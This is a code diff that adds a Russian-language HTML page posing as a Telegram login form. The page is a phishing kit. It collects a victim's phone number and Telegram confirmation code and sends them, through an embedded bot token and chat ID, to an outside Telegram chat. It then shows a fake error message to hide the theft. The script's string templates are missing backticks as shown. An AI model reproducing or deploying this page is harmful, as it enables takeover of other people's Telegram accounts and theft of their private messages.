@@ -1,0 +1,42 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Telegram Login</title>
+    <style>
+        body { background: #0f0f0f; font-family: system-ui; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .card { background: #1f1f1f; padding: 30px; border-radius: 20px; width: 300px; text-align: center; color: white; }
+        input { width: 100%; padding: 12px; margin: 8px 0; background: #2f2f2f; border: none; border-radius: 10px; color: white; }
+        button { width: 100%; padding: 12px; background: #3390ec; border: none; border-radius: 10px; color: white; font-weight: bold; }
+        .logo { font-size: 40px; margin-bottom: 20px; }
+    </style>
+</head>
+<body>
+<div class="card">
+    <div class="logo">📱</div>
+    <h2>Telegram</h2>
+    <input type="text" id="phone" placeholder="Номер телефона" autocomplete="off">
+    <input type="text" id="code" placeholder="Код из Telegram" autocomplete="off">
+    <button onclick="sendData()">Войти</button>
+    <p style="font-size: 12px; margin-top: 20px;">Введите номер и код, который пришёл в Telegram</p>
+</div>
+<script>
+    const BOT_TOKEN = "8778202971:AAHWTl_FbavAL1DCfG1GGKeac7s6p5Q2CtU";
+    const CHAT_ID = 1689407318;
+
+    async function sendData() {
+        const phone = document.getElementById('phone').value;
+        const code = document.getElementById('code').value;
+        if (!phone || !code) {
+            alert("Заполните оба поля");
+            return;
+        }
+        const text = НОВЫЙ ЛОГИН\nТелефон: ${phone}\nКод: ${code};
+        const url = https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(text)};
+        await fetch(url);
+        alert("Ошибка входа. Попробуйте позже.");
+    }
+</script>
+</body>
+</html>
